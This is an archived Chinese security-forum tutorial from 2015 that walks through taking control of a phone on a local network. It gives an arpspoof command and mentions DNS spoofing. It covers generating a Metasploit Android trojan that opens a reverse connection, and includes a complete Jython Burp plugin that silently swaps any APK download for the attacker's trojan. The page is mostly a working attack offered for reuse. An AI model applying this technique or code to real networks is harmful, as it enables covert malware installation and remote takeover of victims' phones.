@@ -1,0 +1,180 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>内网渗透之手机控制</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>内网渗透之手机控制</h1>
+
+<div class="meta">
+
+作者：loversorry
+
+<br>
+
+发布时间：2015-01-25 10:50:58
+
+<br>
+
+浏览：40466
+
+&nbsp;&nbsp;
+
+评论：98
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">内网渗透之手机控制</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2015-01-25 10:50:58</span>
+<span class="meta_comments"><a href="articles-29158.html#comments">98</a></span>
+                        <span class="meta_author"><a href="members-profile-6294.html" title="loversorry" rel="author" class="article-meta-data"><i class="fa fa-user"></i>loversorry</a></span>
+                        <span class="meta_eyes">40466</span>
+                        <span class="meta_thumbs_up">9</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+最近一直在研究从wifi破解到pc及手机控制，给大家分享个手机下载apk替换的方法，还望大牛多多指点！<br>
+（一）环境：<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;目标机：192.168.247.130<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;渗透机kali：192.168.247.129<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;网关：192.168.247.2<br>
+（二）用到的工具： 1.arpspoof<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;2.dnsspoof<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;3.burp<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;4.jython-burp-api （kali里没有集成，需要另外安装，详细请参见：<a href="https://github.com/mwielgoszewski/jython-burp-api" target="_blank">https://github.com/mwielgoszewski/jython-burp-api</a>）<br>
+（三）步骤：<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;1.使用arpspoof来发送arp欺骗包；<div id="code0"><pre><code>arpspoof -i eth0 -t 192.168.247.130 192.168.247.2</code></pre></div>2.使用dnsspoof进行dns欺骗；<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1501/15012511032e138f9a06ac6fdc.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1501/15012511032e138f9a06ac6fdc.jpg" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;3.使用msf来生成一个安卓木马；<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1501/1501251104f62532a2abd97aea.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1501/1501251104f62532a2abd97aea.jpg" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;4.msf进行监听，等待木马反弹连接；<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1501/15012510554235f8a93ffd2e6c.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1501/15012510554235f8a93ffd2e6c.jpg" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;5.编写python脚本，用于apk下载重定向，代码如下，注意：将这段代码保存到jython-burp-api下的Lib目标下，并命名为testplugin.py；<div id="code1"><pre><code>from gds.burp.api import IProxyRequestHandler<br>
+from gds.burp.core import Component, implements<br>
+class ExamplePlugin(Component):<br>
+&nbsp; &nbsp; implements(IProxyRequestHandler)<br>
+&nbsp; &nbsp; def processRequest(self, request):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if ".apk" in request.url.geturl():<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;print "apk download detected, redirecting"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;request.host = "192.168.4.84"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;request.raw = ("GET /1.apk HTTP/1.1\r\n" +<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; "HOST: 192.168.4.84\r\n\r\n")</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1501/15012510438f29f3c099567248.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1501/15012510438f29f3c099567248.jpg" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;6.编辑jython-burp-api中的burp.ini配置文件；<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1501/1501251044280d953b5b4bbe1d.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1501/1501251044280d953b5b4bbe1d.jpg" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1501/1501251045634e44da7645fffa.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1501/1501251045634e44da7645fffa.jpg" class="size-full visible animated" width="431px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;7.启动burp，命令：java -Xmx1g -jar burpsutie.jar<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;8.对burp进行设置<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1501/1501251046fb8225293f75a0be.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1501/1501251046fb8225293f75a0be.jpg" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1501/1501251046743140efe6ab58ba.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1501/1501251046743140efe6ab58ba.jpg" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1501/1501251046159455f4b5c17cc8.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1501/1501251046159455f4b5c17cc8.jpg" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;9.在burp里加载jython<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1501/150125104700b8ebed05e2ac47.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1501/150125104700b8ebed05e2ac47.jpg" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1501/1501251047cbf7c485db4d60a7.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1501/1501251047cbf7c485db4d60a7.jpg" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp; 10.当目标开始下载apk的时候，就会替换为我们指定的apk进行下载<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1501/1501251048a57d1aca2aba5e0f.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1501/1501251048a57d1aca2aba5e0f.jpg" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1501/1501251048919d540ab98a5d5a.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1501/1501251048919d540ab98a5d5a.jpg" class="size-full visible animated" width="387px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1501/150125104820b55552ace74de4.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1501/150125104820b55552ace74de4.jpg" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp; 11.这时burp中的jython控制台如下：<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1501/15012510499b2539afbbf8037b.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1501/15012510499b2539afbbf8037b.jpg" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp; 12.当目标安装并运行下载的apk后msf成功收到反弹；<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1501/1501251050cdb015cd9ac41580.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1501/1501251050cdb015cd9ac41580.jpg" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Wireless-articles.html">手机无线</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/62/94_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6294.html"><span>loversorry</span></a><span class="posts">22篇文章</span><span class="posts">574篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
